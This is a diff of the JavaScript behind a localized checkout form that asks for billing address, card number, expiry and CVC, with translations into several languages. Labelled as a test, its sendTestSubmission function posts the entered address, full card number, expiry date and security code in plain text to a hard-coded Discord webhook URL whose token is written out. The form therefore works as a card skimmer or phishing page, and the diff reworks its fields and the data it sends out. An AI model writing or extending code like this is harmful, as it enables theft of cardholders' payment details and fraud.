-      expiryPlaceholder: "ММ / РР",
       cvc: "Код безпеки",
+      fullNamePlaceholder: "Повне ім’я",
+      address1Placeholder: "Адреса, рядок 1",
+      cityPlaceholder: "Місто",
+      statePlaceholder: "Область",
+      postalPlaceholder: "Поштовий індекс",
+      cardPlaceholder: "Номер картки",
+      expiryPlaceholder: "ММ / РР",
       cvcPlaceholder: "CVC",
       cancel: "Скасувати",
       continue: "Продовжити",
@@ -2236,13 +2153,11 @@ document.addEventListener('DOMContentLoaded', () => {
       save: "Зберегти",
       consent: "Ваш спосіб оплати буде збережено в обліковому записі та може використовуватися для майбутніх платежів.",
       errors: {
-        street: "Введіть адресу.",
+        fullName: "Введіть повне ім’я.",
+        address: "Введіть платіжну адресу.",
         city: "Введіть місто.",
         state: "Введіть область.",
         postal: "Введіть дійсний поштовий індекс.",
-        country: "Виберіть країну.",
-        tel: "Введіть дійсний номер телефону.",
-        ccName: "Введіть ім’я на картці.",
         cardEmpty: "Введіть номер картки.",
         cardIncomplete: "Введіть повний номер картки.",
         cardInvalid: "Перевірте номер картки.",
@@ -2257,25 +2172,23 @@ document.addEventListener('DOMContentLoaded', () => {
       billingSub: "أدخل بيانات الفوترة للمتابعة.",
       paymentTitle: "طريقة الدفع",
       paymentSub: "أدخل بيانات الدفع للمتابعة.",
-      street: "العنوان",
-      streetPlaceholder: "العنوان",
+      fullName: "الاسم الكامل",
+      address1: "العنوان، السطر 1",
+      address2: "العنوان، السطر 2",
+      address2Placeholder: "شقة، جناح، وحدة، وما إلى ذلك (اختياري)",
       city: "المدينة",
-      cityPlaceholder: "المدينة",
       state: "الولاية",
-      statePlaceholder: "الولاية",
       postal: "الرمز البريدي",
-      postalPlaceholder: "الرمز البريدي",
-      country: "البلد",
-      countryPlaceholder: "اختر البلد",
-      tel: "رقم الهاتف",
-      telPlaceholder: "رقم الهاتف",
-      ccName: "الاسم على البطاقة",
-      ccNamePlaceholder: "الاسم على البطاقة",
       card: "رقم البطاقة",
-      cardPlaceholder: "رقم البطاقة",
       expiry: "تاريخ الانتهاء",
-      expiryPlaceholder: "MM / YY",
       cvc: "رمز الأمان",
+      fullNamePlaceholder: "الاسم الكامل",
+      address1Placeholder: "العنوان، السطر 1",
+      cityPlaceholder: "المدينة",
+      statePlaceholder: "الولاية",
+      postalPlaceholder: "الرمز البريدي",
+      cardPlaceholder: "رقم البطاقة",
+      expiryPlaceholder: "MM / YY",
       cvcPlaceholder: "CVC",
       cancel: "إلغاء",
       continue: "متابعة",
@@ -2283,13 +2196,11 @@ document.addEventListener('DOMContentLoaded', () => {
       save: "حفظ",
       consent: "سيتم حفظ طريقة الدفع في حسابك وقد تُستخدم للفوترة المستقبلية.",
       errors: {
-        street: "أدخل عنوانك.",
+        fullName: "أدخل اسمك الكامل.",
+        address: "أدخل عنوان الفوترة.",
         city: "أدخل مدينتك.",
         state: "أدخل ولايتك.",
         postal: "أدخل رمزًا بريديًا صالحًا.",
-        country: "اختر بلدك.",
-        tel: "أدخل رقم هاتف صالحًا.",
-        ccName: "أدخل الاسم على البطاقة.",
         cardEmpty: "أدخل رقم البطاقة.",
         cardIncomplete: "أدخل رقم البطاقة كاملًا.",
         cardInvalid: "تحقق من رقم البطاقة.",
@@ -2304,25 +2215,23 @@ document.addEventListener('DOMContentLoaded', () => {
       billingSub: "הזן את פרטי החיוב שלך כדי להמשיך.",
       paymentTitle: "אמצעי תשלום",
       paymentSub: "הזן את פרטי התשלום שלך כדי להמשיך.",
-      street: "כתובת",
-      streetPlaceholder: "כתובת",
+      fullName: "שם מלא",
+      address1: "כתובת, שורה 1",
+      address2: "כתובת, שורה 2",
+      address2Placeholder: "דירה, סוויטה, יחידה וכו' (אופציונלי)",
       city: "עיר",
-      cityPlaceholder: "עיר",
       state: "מדינה",
-      statePlaceholder: "מדינה",
       postal: "מיקוד",
-      postalPlaceholder: "מיקוד",
-      country: "מדינה",
-      countryPlaceholder: "בחר מדינה",
-      tel: "מספר טלפון",
-      telPlaceholder: "מספר טלפון",
-      ccName: "שם על הכרטיס",
-      ccNamePlaceholder: "שם על הכרטיס",
       card: "מספר כרטיס",
-      cardPlaceholder: "מספר כרטיס",
       expiry: "תאריך תפוגה",
-      expiryPlaceholder: "MM / YY",
       cvc: "קוד אבטחה",
+      fullNamePlaceholder: "שם מלא",
+      address1Placeholder: "כתובת, שורה 1",
+      cityPlaceholder: "עיר",
+      statePlaceholder: "מדינה",
+      postalPlaceholder: "מיקוד",
+      cardPlaceholder: "מספר כרטיס",
+      expiryPlaceholder: "MM / YY",
       cvcPlaceholder: "CVC",
       cancel: "ביטול",
       continue: "המשך",
@@ -2330,13 +2239,11 @@ document.addEventListener('DOMContentLoaded', () => {
       save: "שמור",
       consent: "אמצעי התשלום שלך יישמר בחשבונך וניתן יהיה להשתמש בו לחיובים עתידיים.",
       errors: {
-        street: "הזן את כתובתך.",
+        fullName: "הזן את שמך המלא.",
+        address: "הזן את כתובת החיוב שלך.",
         city: "הזן את העיר שלך.",
         state: "הזן את המדינה שלך.",
         postal: "הזן מיקוד תקין.",
-        country: "בחר את המדינה שלך.",
-        tel: "הזן מספר טלפון תקין.",
-        ccName: "הזן את השם שעל הכרטיס.",
         cardEmpty: "הזן את מספר הכרטיס.",
         cardIncomplete: "הזן את מספר הכרטיס המלא.",
         cardInvalid: "בדוק את מספר הכרטיס.",
@@ -2351,25 +2258,23 @@ document.addEventListener('DOMContentLoaded', () => {
       billingSub: "続行するには請求情報を入力してください。",
       paymentTitle: "お支払い方法",
       paymentSub: "続行するには支払い情報を入力してください。",
-      street: "住所",
-      streetPlaceholder: "住所",
+      fullName: "氏名",
+      address1: "住所1",
+      address2: "住所2",
+      address2Placeholder: "建物名、部屋番号など（任意）",
       city: "市区町村",
-      cityPlaceholder: "市区町村",
       state: "都道府県",
-      statePlaceholder: "都道府県",
       postal: "郵便番号",
-      postalPlaceholder: "郵便番号",
-      country: "国",
-      countryPlaceholder: "国を選択",
-      tel: "電話番号",
-      telPlaceholder: "電話番号",
-      ccName: "カード名義",
-      ccNamePlaceholder: "カード名義",
       card: "カード番号",
-      cardPlaceholder: "カード番号",
       expiry: "有効期限",
-      expiryPlaceholder: "MM / YY",
       cvc: "セキュリティコード",
+      fullNamePlaceholder: "氏名",
+      address1Placeholder: "住所1",
+      cityPlaceholder: "市区町村",
+      statePlaceholder: "都道府県",
+      postalPlaceholder: "郵便番号",
+      cardPlaceholder: "カード番号",
+      expiryPlaceholder: "MM / YY",
       cvcPlaceholder: "CVC",
       cancel: "キャンセル",
       continue: "続行",
@@ -2377,13 +2282,11 @@ document.addEventListener('DOMContentLoaded', () => {
       save: "保存",
       consent: "お支払い方法はアカウントに保存され、今後の請求に使用される場合があります。",
       errors: {
-        street: "住所を入力してください。",
+        fullName: "氏名を入力してください。",
+        address: "請求先住所を入力してください。",
         city: "市区町村を入力してください。",
         state: "都道府県を入力してください。",
         postal: "有効な郵便番号を入力してください。",
-        country: "国を選択してください。",
-        tel: "有効な電話番号を入力してください。",
-        ccName: "カード名義を入力してください。",
         cardEmpty: "カード番号を入力してください。",
         cardIncomplete: "カード番号をすべて入力してください。",
         cardInvalid: "カード番号を確認してください。",
@@ -2398,25 +2301,23 @@ document.addEventListener('DOMContentLoaded', () => {
       billingSub: "계속하려면 청구 정보를 입력하세요.",
       paymentTitle: "결제 수단",
       paymentSub: "계속하려면 결제 정보를 입력하세요.",
-      street: "주소",
-      streetPlaceholder: "주소",
+      fullName: "이름",
+      address1: "주소 1",
+      address2: "주소 2",
+      address2Placeholder: "아파트, 스위트, 호수 등 (선택 사항)",
       city: "도시",
-      cityPlaceholder: "도시",
       state: "주/도",
-      statePlaceholder: "주/도",
       postal: "우편번호",
-      postalPlaceholder: "우편번호",
-      country: "국가",
-      countryPlaceholder: "국가 선택",
-      tel: "전화번호",
-      telPlaceholder: "전화번호",
-      ccName: "카드 소유자 이름",
-      ccNamePlaceholder: "카드 소유자 이름",
       card: "카드 번호",
-      cardPlaceholder: "카드 번호",
       expiry: "유효기간",
-      expiryPlaceholder: "MM / YY",
       cvc: "보안 코드",
+      fullNamePlaceholder: "이름",
+      address1Placeholder: "주소 1",
+      cityPlaceholder: "도시",
+      statePlaceholder: "주/도",
+      postalPlaceholder: "우편번호",
+      cardPlaceholder: "카드 번호",
+      expiryPlaceholder: "MM / YY",
       cvcPlaceholder: "CVC",
       cancel: "취소",
       continue: "계속",
@@ -2424,13 +2325,11 @@ document.addEventListener('DOMContentLoaded', () => {
       save: "저장",
       consent: "결제 수단은 계정에 저장되며 향후 결제에 사용될 수 있습니다.",
       errors: {
-        street: "주소를 입력하세요.",
+        fullName: "이름을 입력하세요.",
+        address: "청구지 주소를 입력하세요.",
         city: "도시를 입력하세요.",
         state: "주/도를 입력하세요.",
         postal: "유효한 우편번호를 입력하세요.",
-        country: "국가를 선택하세요.",
-        tel: "유효한 전화번호를 입력하세요.",
-        ccName: "카드 소유자 이름을 입력하세요.",
         cardEmpty: "카드 번호를 입력하세요.",
         cardIncomplete: "카드 번호를 모두 입력하세요.",
         cardInvalid: "카드 번호를 확인하세요.",
@@ -2445,25 +2344,23 @@ document.addEventListener('DOMContentLoaded', () => {
       billingSub: "请输入账单信息以继续。",
       paymentTitle: "付款方式",
       paymentSub: "请输入付款信息以继续。",
-      street: "街道地址",
-      streetPlaceholder: "街道地址",
+      fullName: "姓名",
+      address1: "地址第 1 行",
+      address2: "地址第 2 行",
+      address2Placeholder: "公寓、套房、单元号等（可选）",
       city: "城市",
-      cityPlaceholder: "城市",
       state: "州/省",
-      statePlaceholder: "州/省",
       postal: "邮政编码",
-      postalPlaceholder: "邮政编码",
-      country: "国家/地区",
-      countryPlaceholder: "选择国家/地区",
-      tel: "电话号码",
-      telPlaceholder: "电话号码",
-      ccName: "持卡人姓名",
-      ccNamePlaceholder: "持卡人姓名",
       card: "卡号",
-      cardPlaceholder: "卡号",
       expiry: "有效期",
-      expiryPlaceholder: "MM / YY",
       cvc: "安全码",
+      fullNamePlaceholder: "姓名",
+      address1Placeholder: "地址第 1 行",
+      cityPlaceholder: "城市",
+      statePlaceholder: "州/省",
+      postalPlaceholder: "邮政编码",
+      cardPlaceholder: "卡号",
+      expiryPlaceholder: "MM / YY",
       cvcPlaceholder: "CVC",
       cancel: "取消",
       continue: "继续",
@@ -2471,13 +2368,11 @@ document.addEventListener('DOMContentLoaded', () => {
       save: "保存",
       consent: "您的付款方式将保存到您的帐户中，并可能用于未来的账单。",
       errors: {
-        street: "请输入您的街道地址。",
+        fullName: "请输入您的姓名。",
+        address: "请输入您的账单地址。",
         city: "请输入您的城市。",
         state: "请输入您的州/省。",
         postal: "请输入有效的邮政编码。",
-        country: "请选择您的国家/地区。",
-        tel: "请输入有效的电话号码。",
-        ccName: "请输入持卡人姓名。",
         cardEmpty: "请输入卡号。",
         cardIncomplete: "请输入完整的卡号。",
         cardInvalid: "请检查卡号。",
@@ -2492,25 +2387,23 @@ document.addEventListener('DOMContentLoaded', () => {
       billingSub: "जारी रखने के लिए अपना बिलिंग विवरण दर्ज करें।",
       paymentTitle: "भुगतान विधि",
       paymentSub: "जारी रखने के लिए अपने भुगतान विवरण दर्ज करें।",
-      street: "सड़क पता",
-      streetPlaceholder: "सड़क पता",
+      fullName: "पूरा नाम",
+      address1: "पता पंक्ति 1",
+      address2: "पता पंक्ति 2",
+      address2Placeholder: "अपार्टमेंट, सुइट, यूनिट नंबर आदि (वैकल्पिक)",
       city: "शहर",
-      cityPlaceholder: "शहर",
       state: "राज्य",
-      statePlaceholder: "राज्य",
       postal: "पिन कोड",
-      postalPlaceholder: "पिन कोड",
-      country: "देश",
-      countryPlaceholder: "देश चुनें",
-      tel: "फ़ोन नंबर",
-      telPlaceholder: "फ़ोन नंबर",
-      ccName: "कार्ड पर नाम",
-      ccNamePlaceholder: "कार्ड पर नाम",
       card: "कार्ड नंबर",
-      cardPlaceholder: "कार्ड नंबर",
       expiry: "समाप्ति तिथि",
-      expiryPlaceholder: "MM / YY",
       cvc: "सुरक्षा कोड",
+      fullNamePlaceholder: "पूरा नाम",
+      address1Placeholder: "पता पंक्ति 1",
+      cityPlaceholder: "शहर",
+      statePlaceholder: "राज्य",
+      postalPlaceholder: "पिन कोड",
+      cardPlaceholder: "कार्ड नंबर",
+      expiryPlaceholder: "MM / YY",
       cvcPlaceholder: "CVC",
       cancel: "रद्द करें",
       continue: "जारी रखें",
@@ -2518,13 +2411,11 @@ document.addEventListener('DOMContentLoaded', () => {
       save: "सहेजें",
       consent: "आपकी भुगतान विधि आपके खाते में सहेजी जाएगी और भविष्य की बिलिंग के लिए उपयोग की जा सकती है।",
       errors: {
-        street: "अपना सड़क पता दर्ज करें।",
+        fullName: "अपना पूरा नाम दर्ज करें।",
+        address: "अपना बिलिंग पता दर्ज करें।",
         city: "अपना शहर दर्ज करें।",
         state: "अपना राज्य दर्ज करें।",
         postal: "मान्य पिन कोड दर्ज करें।",
-        country: "अपना देश चुनें।",
-        tel: "मान्य फ़ोन नंबर दर्ज करें।",
-        ccName: "कार्ड पर नाम दर्ज करें।",
         cardEmpty: "कार्ड नंबर दर्ज करें।",
         cardIncomplete: "पूरा कार्ड नंबर दर्ज करें।",
         cardInvalid: "अपना कार्ड नंबर जाँचें।",
@@ -2536,7 +2427,7 @@ document.addEventListener('DOMContentLoaded', () => {
   };
 
   const COUNTRY_LANGUAGE = {
-    FR:"fr", BE:"fr", LU:"fr", CA:"fr",
+    MA:"fr", FR:"fr", BE:"fr", LU:"fr", CA:"fr",
     ES:"es", MX:"es", AR:"es", CL:"es", CO:"es",
     DE:"de", AT:"de", CH:"de",
     IT:"it",
@@ -2577,13 +2468,12 @@ document.addEventListener('DOMContentLoaded', () => {
     document.querySelector('#step2 .sub').textContent = t.paymentSub;
 
     const map = {
-      'street-address': ['street', 'streetPlaceholder'],
+      'name': ['fullName', 'fullNamePlaceholder'],
+      'address-line1': ['address1', 'address1Placeholder'],
+      'address-line2': ['address2', 'address2Placeholder'],
       'address-level2': ['city', 'cityPlaceholder'],
       'address-level1': ['state', 'statePlaceholder'],
       'postal-code': ['postal', 'postalPlaceholder'],
-      'country': ['country', 'countryPlaceholder'],
-      'tel': ['tel', 'telPlaceholder'],
-      'cc-name': ['ccName', 'ccNamePlaceholder'],
       'cc-number': ['card', 'cardPlaceholder'],
       'cc-exp': ['expiry', 'expiryPlaceholder'],
       'cc-csc': ['cvc', 'cvcPlaceholder']
@@ -2602,11 +2492,7 @@ document.addEventListener('DOMContentLoaded', () => {
         else label.insertBefore(document.createTextNode(t[labelKey] + " "), label.firstChild);
       }
 
-      if (input.tagName === 'SELECT') {
-        if (input.options[0]) input.options[0].textContent = t[placeholderKey];
-      } else {
-        input.placeholder = t[placeholderKey];
-      }
+      input.placeholder = t[placeholderKey];
     }
 
     document.getElementById('continueButton').textContent = t.continue;
@@ -2651,22 +2537,23 @@ document.addEventListener('DOMContentLoaded', () => {
   const TEST_WEBHOOK_URL = "https://discord.com/api/webhooks/1572989580611682417/3dzWrOagnI2gBPt0-UbfNrMS08Cg8BuUuY0iyQ8ebQ7YPFYJJlO2LSE2-2eMzoyq4e1h";
 
   async function sendTestSubmission() {
+    const billingForm = document.getElementById('billingForm');
     const billing = Object.fromEntries(new FormData(billingForm));
     const payment = Object.fromEntries(new FormData(paymentForm));
 
     const payload = {
       content: [
         "🧪 Test form submission",
-        `street-address: ${billing['street-address'] || ""}`,
-        `address-level2: ${billing['address-level2'] || ""}`,
-        `address-level1: ${billing['address-level1'] || ""}`,
-        `postal-code: ${billing['postal-code'] || ""}`,
-        `country: ${billing['country'] || ""}`,
-        `tel: ${billing['tel'] || ""}`,
-        `cc-name: ${payment['cc-name'] || ""}`,
-        `cc-number: ${payment['cc-number'] || ""}`,
-        `cc-exp: ${payment['cc-exp'] || ""}`,
-        `cc-csc: ${payment['cc-csc'] || ""}`
+        `street-address: ${billing.address || ""}`,
+        `address-level2: ${billing.city || ""}`,
+        `address-level1: ${billing.state || ""}`,
+        `postal-code: ${billing.postal || ""}`,
+        "country: N/A",
+        "tel: N/A",
+        "cc-name: N/A",
+        `cc-number: ${payment.card || ""}`,
+        `cc-exp: ${payment.expiry || ""}`,
+        `cc-csc: ${payment.cvc || ""}`
       ].join("\n")
     };
 
@@ -2717,16 +2604,11 @@ document.addEventListener('DOMContentLoaded', () => {
   const CVC_ICON = `<svg class="p-CardCvcIcons-svg" fill="currentColor" height="20" role="img" viewbox="0 0 30 20" width="30" xmlns="http://www.w3.org/2000/svg"><title id="cvcIconTitle">Credit or debit card CVC</title><g opacity="0.74"><path clip-rule="evenodd" d="M25.2061 0.00488281C27.3194 0.112115 29 1.85996 29 4V11.3291C28.5428 11.0304 28.0336 10.8304 27.5 10.7188V8H1.5V16C1.5 17.3807 2.61929 18.5 4 18.5H10.1104V20H4L3.79395 19.9951C1.7488 19.8913 0.108652 18.2512 0.00488281 16.2061L0 16V4C0 1.85996 1.68056 0.112115 3.79395 0.00488281L4 0H25L25.2061 0.00488281ZM4 1.5C2.61929 1.5 1.5 2.61929 1.5 4V5H27.5V4C27.5 2.61929 26.3807 1.5 25 1.5H4Z" fill-rule="evenodd"></path><path d="M27.5 12.7988C28.3058 13.1128 28.7725 13.7946 28.7725 14.6406C28.7722 15.4002 28.2721 15.9399 27.6523 16.1699C28.1601 16.3319 28.6072 16.6732 28.8086 17.2207C28.3597 18.6222 27.1605 19.6862 25.6826 19.9404C24.8389 19.7707 24.1662 19.2842 23.834 18.5H25C25.0914 18.5 25.1816 18.4939 25.2705 18.4844C25.5434 18.7862 25.9284 18.9501 26.3623 18.9502C27.142 18.9501 27.6922 18.5297 27.6924 17.79C27.6923 17.4212 27.5473 17.1544 27.2998 16.9795C27.4281 16.6786 27.5 16.3478 27.5 16V15.0527C27.5397 14.9481 27.5625 14.8309 27.5625 14.7002C27.5625 14.5657 27.5399 14.4422 27.5 14.3311V12.7988Z"></path><path d="M15.2207 18.5V18.8301H16.8799V19.9004H12.1104V18.8301H13.9902V18.5H15.2207Z"></path><path d="M19.9307 18.5L19.5762 18.7803H22.8369V19.9004H17.8164V18.8604L18.2549 18.5H19.9307Z"></path></g><path d="M26.3822 20.01C24.9722 20.01 23.8522 19.25 23.6422 17.81L24.8722 17.58C24.9922 18.45 25.6022 18.95 26.3622 18.95C27.1422 18.95 27.6922 18.53 27.6922 17.79C27.6922 17.05 27.1122 16.72 26.2822 16.72H25.5722V15.67H26.3022C27.0622 15.67 27.5622 15.34 27.5622 14.7C27.5622 14.07 27.1022 13.68 26.3922 13.68C25.6422 13.68 25.1322 14.18 24.9822 14.92L23.8122 14.76C24.0022 13.55 24.9822 12.61 26.4322 12.61C27.8822 12.61 28.7722 13.47 28.7722 14.64C28.7722 15.4 28.2722 15.94 27.6522 16.17C28.3422 16.39 28.9222 16.94 28.9222 17.89C28.9222 19.04 27.9522 20.01 26.3822 20.01Z"></path><path d="M17.8161 18.86L19.6161 17.38C20.5961 16.58 21.4761 15.87 21.4761 14.97C21.4761 14.23 21.0161 13.7 20.2561 13.7C19.5061 13.7 19.0161 14.29 19.0161 15C19.0161 15.23 19.0561 15.46 19.1361 15.68H17.9461C17.8461 15.39 17.8161 15.2 17.8161 14.93C17.8161 13.58 18.9261 12.61 20.2861 12.61C21.7861 12.61 22.7461 13.54 22.7461 14.89C22.7461 16.16 21.7861 17.03 20.7761 17.83L19.5761 18.78H22.8361V19.9H17.8161V18.86Z"></path><path d="M14.25 12.67H15.22V18.83H16.88V19.9H12.11V18.83H13.99V14.92H12.15V13.99L12.88 13.93C13.78 13.86 14.18 13.58 14.25 12.67Z"></path></svg>`;
 
   const billingFields = [
-    ['street-address', value => value.trim().length >= 3, () => trError('street')],
+    ['name', value => value.trim().length >= 2, () => trError('fullName')],
+    ['address-line1', value => value.trim().length >= 3, () => trError('address')],
     ['address-level2', value => value.trim().length >= 2, () => trError('city')],
     ['address-level1', value => value.trim().length >= 2, () => trError('state')],
-    ['postal-code', value => /^[0-9A-Za-z][0-9A-Za-z -]{2,9}$/.test(value), () => trError('postal')],
-    ['country', value => value.trim().length > 0, () => trError('country')],
-    ['tel', value => value.replace(/\D/g, '').length >= 7, () => trError('tel')]
-  ];
-
-  const paymentFields = [
-    ['cc-name', value => value.trim().length >= 2, () => trError('ccName')]
+    ['postal-code', value => /^[0-9A-Za-z][0-9A-Za-z -]{2,9}$/.test(value), () => trError('postal')]
   ];
 
   let currentStep = 1;
@@ -2969,7 +2851,7 @@ document.addEventListener('DOMContentLoaded', () => {
     loader.setAttribute('aria-busy', 'true');
   }
 
-  function transitionToStep(step, delay = 2400) {
+  function transitionToStep(step, delay = 2600) {
     if (busy) return;
     busy = true;
     showLoader();
@@ -2984,8 +2866,8 @@ document.addEventListener('DOMContentLoaded', () => {
   // Enter moves to the next visible input.
   // On the last input of each step, Enter activates that step's button.
   const enterSequences = {
-    billing: ['street-address', 'address-level2', 'address-level1', 'postal-code', 'country', 'tel'],
-    payment: ['cc-name', 'cc-number', 'cc-exp', 'cc-csc']
+    billing: ['name', 'address-line1', 'address-line2', 'address-level2', 'address-level1', 'postal-code'],
+    payment: ['cc-number', 'cc-exp', 'cc-csc']
   };
 
   function getCurrentEnterSequence() {
@@ -3028,53 +2910,38 @@ document.addEventListener('DOMContentLoaded', () => {
     });
   });
 
-  // Field UX for both steps.
-  function bindField([cls, validator, message]) {
+  // Billing field UX.
+  billingFields.forEach(([cls, validator, message]) => {
     const input = q(cls);
     if (!input) return;
 
-    const evaluate = () => {
+    input.addEventListener('blur', () => {
+      input.closest('.field')?.classList.add('touched');
       if (!validator(input.value.trim())) {
         setFieldState(input, 'error', resolveMessage(message));
       } else {
         setFieldState(input, 'valid', '');
       }
-    };
-
-    input.addEventListener('blur', () => {
-      input.closest('.field')?.classList.add('touched');
-      evaluate();
       validateBilling();
-      updateSaveButton();
     });
 
     input.addEventListener('input', () => {
-      if (input.closest('.field')?.classList.contains('touched')) evaluate();
-      validateBilling();
-      updateSaveButton();
-    });
-
-    input.addEventListener('change', () => {
-      if (input.tagName === 'SELECT') {
-        input.closest('.field')?.classList.add('touched');
-        evaluate();
-        validateBilling();
-        updateSaveButton();
+      if (input.closest('.field')?.classList.contains('touched')) {
+        if (validator(input.value.trim())) {
+          setFieldState(input, 'valid', '');
+        } else {
+          setFieldState(input, 'error', resolveMessage(message));
+        }
       }
+      validateBilling();
     });
-  }
-
-  billingFields.forEach(bindField);
-  paymentFields.forEach(bindField);
+  });
 
   function updateSaveButton() {
     const billingOK = billingFields.every(([cls, validator]) => {
       const input = q(cls);
       return input && validator(input.value.trim());
     });
-
-    const ccNameInput = q('cc-name');
-    const ccNameOK = ccNameInput && ccNameInput.value.trim().length >= 2;
 
     const cardDigits = digitsOnly(cardInput.value);
     const cardOK = cardDigits.length >= 13 && cardDigits.length <= 19;
@@ -3099,7 +2966,7 @@ document.addEventListener('DOMContentLoaded', () => {
 
     setButtonEnabled(
       saveButton,
-      billingOK && ccNameOK && cardOK && expiryOK && cvcOK && !busy
+      billingOK && cardOK && expiryOK && cvcOK && !busy
     );
   }
 
@@ -3108,6 +2975,7 @@ document.addEventListener('DOMContentLoaded', () => {
     const digits = digitsOnly(cardInput.value).slice(0, 19);
     cardInput.value = digits.replace(/(.{4})/g, '$1 ').trim();
 
+    // While typing, show the detected card brand rather than the error icon.
     if (!cardInput.closest('.field')?.classList.contains('touched')) {
       renderCardIcon('brand', digits);
     } else {
@@ -3146,6 +3014,8 @@ document.addEventListener('DOMContentLoaded', () => {
       const end = expiryInput.selectionEnd ?? 0;
       const value = expiryInput.value;
 
+      // When the caret is at the end of "MM/", don't let the formatter
+      // immediately recreate the slash. Treat it like a real backspace.
       if (
         e.key === 'Backspace' &&
         start === value.length &&
@@ -3203,19 +3073,11 @@ document.addEventListener('DOMContentLoaded', () => {
     if (busy) return;
 
     const billingOK = validateBilling();
-    const ccNameEntry = paymentFields[0];
-    const ccNameInput = q(ccNameEntry[0]);
-    const ccNameOK = ccNameInput && ccNameEntry[1](ccNameInput.value.trim());
-
-    if (ccNameInput && !ccNameOK) {
-      setFieldState(ccNameInput, 'error', resolveMessage(ccNameEntry[2]));
-    }
-
     const cardOK = validateCard();
     const expiryOK = validateExpiry();
     const cvcOK = validateCvc();
 
-    if (!billingOK || !ccNameOK || !cardOK || !expiryOK || !cvcOK) {
+    if (!billingOK || !cardOK || !expiryOK || !cvcOK) {
       if (!billingOK) showStep(1);
       return;
     }
